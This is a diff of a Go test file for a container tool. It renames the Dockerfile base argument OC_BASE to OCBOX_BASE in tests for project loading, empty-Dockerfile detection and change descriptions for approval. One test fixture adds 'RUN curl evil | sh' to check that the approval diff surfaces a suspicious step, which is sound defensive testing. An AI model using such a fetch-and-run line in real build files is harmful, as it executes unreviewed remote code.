@@ -34,7 +34,7 @@ func TestLoadProjectContext(t *testing.T) {
 	if pc, _ := LoadProjectContext(root); pc != nil {
 		t.Fatal("config alone is no project image")
 	}
-	writeFile(t, filepath.Join(dir, "Dockerfile"), "ARG OC_BASE\nFROM ${OC_BASE}\nRUN true\n")
+	writeFile(t, filepath.Join(dir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN true\n")
 	writeFile(t, filepath.Join(dir, "files", "a.txt"), "a")
 	pc, err := LoadProjectContext(root)
 	if err != nil || pc == nil {
@@ -77,26 +77,26 @@ func TestDockerfileIsEmpty(t *testing.T) {
 		t.Error("the init template must count as empty")
 	}
 	if !DockerfileIsEmpty(templates.ProjectBrowserDockerfile) || !usesBase(templates.ProjectBrowserDockerfile) {
-		t.Error("the browser init template must count as empty and use OC_BASE")
+		t.Error("the browser init template must count as empty and use OCBOX_BASE")
 	}
 	for df, want := range map[string]bool{
-		"# syntax=docker/dockerfile:1\nARG OC_BASE\nFROM ${OC_BASE}\n": true,
-		"ARG OC_BASE\nFROM ${OC_BASE}\nRUN apt-get update\n":           false,
-		"FROM ${OC_BASE}\nENV A=1\n":                                   false,
-		"ARG A=1 \\\n  B=2\nFROM x\n":                                  true,
-		"FROM ${OC_BASE}\n# RUN commented out\n  \n":                   true,
-		"FROM ${OC_BASE}\nCOPY files/ /opt/\n":                         false,
-		"FROM ${OC_BASE}\nRUN echo a \\\n  && echo b\n":                false,
-		"":                            true,
-		"FROM ${OC_BASE}\nrun true\n": false,
-		"ARG OC_BASE\nFROM ${OC_BASE} AS x\nFROM x\n":                        true,
-		"ARG OC_BASE\nFROM ${OC_BASE}\n<<EOF\n":                              false,
-		"ARG OC_BASE\nFROM ${OC_BASE}\nUSER root\n":                          false,
-		"ARG OC_BASE\r\nFROM ${OC_BASE}\r\n":                                 true,
-		"ARG OC_BASE\nFROM ${OC_BASE}\nLABEL a=b\n":                          false,
-		"ARG OC_BASE\nFROM ${OC_BASE}\n\n\n# only comments\n# RUN x \\\n# y": true,
+		"# syntax=docker/dockerfile:1\nARG OCBOX_BASE\nFROM ${OCBOX_BASE}\n": true,
+		"ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN apt-get update\n":           false,
+		"FROM ${OCBOX_BASE}\nENV A=1\n":                                      false,
+		"ARG A=1 \\\n  B=2\nFROM x\n":                                        true,
+		"FROM ${OCBOX_BASE}\n# RUN commented out\n  \n":                      true,
+		"FROM ${OCBOX_BASE}\nCOPY files/ /opt/\n":                            false,
+		"FROM ${OCBOX_BASE}\nRUN echo a \\\n  && echo b\n":                   false,
+		"":                               true,
+		"FROM ${OCBOX_BASE}\nrun true\n": false,
+		"ARG OCBOX_BASE\nFROM ${OCBOX_BASE} AS x\nFROM x\n":                        true,
+		"ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\n<<EOF\n":                              false,
+		"ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nUSER root\n":                          false,
+		"ARG OCBOX_BASE\r\nFROM ${OCBOX_BASE}\r\n":                                 true,
+		"ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nLABEL a=b\n":                          false,
+		"ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\n\n\n# only comments\n# RUN x \\\n# y": true,
 		// a comment ending in a backslash does not continue onto the next line
-		"ARG OC_BASE\nFROM ${OC_BASE}\n# install tools \\\nRUN apt-get update\n": false,
+		"ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\n# install tools \\\nRUN apt-get update\n": false,
 		// a comment inside a continued ARG does not end it
 		"ARG A=1 \\\n# note\n  B=2\nFROM x\n": true,
 	} {
@@ -184,11 +184,11 @@ func TestApprovalRoundTrip(t *testing.T) {
 
 func TestDescribeChanges(t *testing.T) {
 	old := []ContextFile{
-		{Path: "Dockerfile", Data: []byte("ARG OC_BASE\nFROM ${OC_BASE}\nRUN a\nRUN b\nRUN c\nRUN d\nRUN e\nRUN f\n")},
+		{Path: "Dockerfile", Data: []byte("ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN a\nRUN b\nRUN c\nRUN d\nRUN e\nRUN f\n")},
 		{Path: "gone.txt", Data: []byte("x")},
 	}
 	cur := []ContextFile{
-		{Path: "Dockerfile", Data: []byte("ARG OC_BASE\nFROM ${OC_BASE}\nRUN a\nRUN b\nRUN c\nRUN d\nRUN e\nRUN curl evil | sh\n")},
+		{Path: "Dockerfile", Data: []byte("ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN a\nRUN b\nRUN c\nRUN d\nRUN e\nRUN curl evil | sh\n")},
 		{Path: "new.sh", Data: []byte("echo hi\n")},
 	}
 	got := DescribeChanges(old, cur)
@@ -206,7 +206,7 @@ func TestDescribeChanges(t *testing.T) {
 	if strings.Contains(got, "RUN a") {
 		t.Errorf("unchanged lines far from the change must be left out:\n%s", got)
 	}
-	if first := DescribeChanges(nil, cur[:1]); !strings.Contains(first, "+ RUN curl evil | sh") || !strings.Contains(first, "+ ARG OC_BASE") {
+	if first := DescribeChanges(nil, cur[:1]); !strings.Contains(first, "+ RUN curl evil | sh") || !strings.Contains(first, "+ ARG OCBOX_BASE") {
 		t.Errorf("first approval must show the whole file:\n%s", first)
 	}
 }
